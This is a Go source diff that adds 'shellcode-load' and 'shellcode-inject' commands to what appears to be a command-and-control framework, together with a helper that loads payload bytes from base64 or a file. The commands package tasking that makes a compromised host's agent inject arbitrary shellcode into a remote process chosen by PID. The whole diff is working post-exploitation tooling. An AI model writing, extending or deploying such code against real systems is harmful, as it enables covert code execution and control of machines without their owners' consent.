@@ -174,6 +174,105 @@ func xayahCommands() []mugen.AgentCommand {
 			},
 		},
 		{
+			CommandId:   int(protocol.CmdShellcodeLoad),
+			Name:        "shellcode-load",
+			Description: "Load a shellcode inject technique (PIC bin). Builtin inject is used if none loaded.",
+			NeedAdmin:   false,
+			Params: []mugen.AgentCommandParam{
+				{Name: "technique", IsFilePath: false, IsOptional: false},
+				{Name: "format", IsFilePath: false, IsOptional: false},
+				{Name: "path", IsFilePath: true, IsOptional: false},
+			},
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				techStr, _ := args["technique"].(string)
+				fmtStr, _ := args["format"].(string)
+				var tech, format uint32
+				switch strings.ToLower(strings.TrimSpace(techStr)) {
+				case "inject":
+					tech = protocol.ScTechInject
+				case "spawn":
+					tech = protocol.ScTechSpawn
+				default:
+					return nil, fmt.Errorf("shellcode-load: technique must be inject or spawn")
+				}
+				switch strings.ToLower(strings.TrimSpace(fmtStr)) {
+				case "bin":
+					format = protocol.ScFmtBin
+				case "coff":
+					format = protocol.ScFmtCoff
+				default:
+					return nil, fmt.Errorf("shellcode-load: format must be bin or coff")
+				}
+				bin, src, err := resolveBinaryFile(args, "path")
+				if err != nil {
+					return nil, fmt.Errorf("shellcode-load: %w", err)
+				}
+				if len(bin) == 0 {
+					return nil, fmt.Errorf("shellcode-load: empty binary")
+				}
+				if len(bin) > protocol.MaxMsgSize {
+					return nil, fmt.Errorf("shellcode-load: binary too large (%d bytes)", len(bin))
+				}
+				if id, ok := args["DemonID"].(string); ok {
+					logger.Info("[%s] shellcode-load: tech=%s fmt=%s %d bytes (%s)",
+						id, techStr, fmtStr, len(bin), src)
+				}
+				return protocol.BuildShellcodeLoad(tech, format, bin), nil
+			},
+		},
+		{
+			CommandId:   int(protocol.CmdShellcodeInject),
+			Name:        "shellcode-inject",
+			Description: "Inject shellcode into a remote process (loaded technique or builtin)",
+			NeedAdmin:   false,
+			Params: []mugen.AgentCommandParam{
+				{Name: "Pid", IsFilePath: false, IsOptional: false},
+				{Name: "Arch", IsFilePath: false, IsOptional: false},
+				{Name: "Shellcode Path", IsFilePath: true, IsOptional: false},
+				{Name: "Argument", IsFilePath: false, IsOptional: true},
+			},
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				pidStr, _ := args["Pid"].(string)
+				archStr, _ := args["Arch"].(string)
+				pid64, err := strconv.ParseUint(strings.TrimSpace(pidStr), 10, 32)
+				if err != nil {
+					return nil, fmt.Errorf("shellcode-inject: bad Pid: %w", err)
+				}
+				var arch uint32
+				switch strings.ToLower(strings.TrimSpace(archStr)) {
+				case "x64", "amd64", "64":
+					arch = protocol.ScArchX64
+				case "x86", "i386", "32":
+					arch = protocol.ScArchX86
+				default:
+					return nil, fmt.Errorf("shellcode-inject: Arch must be x64 or x86")
+				}
+				sc, src, err := resolveBinaryFile(args, "Shellcode Path")
+				if err != nil {
+					return nil, fmt.Errorf("shellcode-inject: %w", err)
+				}
+				if len(sc) == 0 {
+					return nil, fmt.Errorf("shellcode-inject: empty shellcode")
+				}
+				if len(sc) > protocol.MaxMsgSize {
+					return nil, fmt.Errorf("shellcode-inject: shellcode too large (%d bytes)", len(sc))
+				}
+				var argv []byte
+				if a, ok := args["Argument"].(string); ok && a != "" {
+					if dec, err := base64.StdEncoding.DecodeString(a); err == nil {
+						argv = dec
+					} else {
+						argv = []byte(a)
+					}
+				}
+				if id, ok := args["DemonID"].(string); ok {
+					logger.Info("[%s] shellcode-inject: pid=%d arch=%s %d bytes (%s)",
+						id, pid64, archStr, len(sc), src)
+				}
+				return protocol.BuildShellcodeInject(uint32(pid64), arch, sc, 0, argv, 0), nil
+			},
+		},
+		{
 			CommandId:   int(protocol.CmdExit),
 			Name:        "exit",
 			Description: "Cleanly terminate the agent",
@@ -489,6 +588,51 @@ func resolveObjectFile(args map[string]any) (data []byte, source string, err err
 		return nil, "", fmt.Errorf("empty file %q", path)
 	}
 	return data, "file:"+path, nil
+}
+
+// resolveBinaryFile loads raw bytes from Mugen args (base64 or filesystem path).
+func resolveBinaryFile(args map[string]any, preferredKey string) (data []byte, source string, err error) {
+	keys := []string{preferredKey, "path", "Path", "Shellcode Path", "File", "file"}
+	var val string
+	var usedKey string
+
+	for _, k := range keys {
+		if k == "" {
+			continue
+		}
+		if v, ok := args[k].(string); ok && strings.TrimSpace(v) != "" {
+			val = v
+			usedKey = k
+			break
+		}
+	}
+	if val == "" {
+		return nil, "", fmt.Errorf("missing binary path/data")
+	}
+
+	if decoded, decErr := base64.StdEncoding.DecodeString(val); decErr == nil && len(decoded) > 0 {
+		// Prefer filesystem path when the decoded string looks like one
+		if p := string(decoded); (strings.Contains(p, "/") || strings.Contains(p, "\\")) &&
+			!strings.ContainsAny(p, "\x00") && len(p) < 512 {
+			if raw, readErr := os.ReadFile(p); readErr == nil && len(raw) > 0 {
+				return raw, "file:"+p, nil
+			}
+		}
+		// Otherwise treat as raw file contents (GUI IsFilePath)
+		if !strings.Contains(val, "/") && !strings.Contains(val, "\\") {
+			return decoded, "base64:"+usedKey, nil
+		}
+	}
+
+	path := val
+	data, readErr := os.ReadFile(path)
+	if readErr != nil {
+		return nil, "", fmt.Errorf("read %q: %w (key=%s)", path, readErr, usedKey)
+	}
+	if len(data) == 0 {
+		return nil, "", fmt.Errorf("empty file %q", path)
+	}
+	return data, "file:" + path, nil
 }
 
 // resolveBinPath locates the compiled shellcode binary.
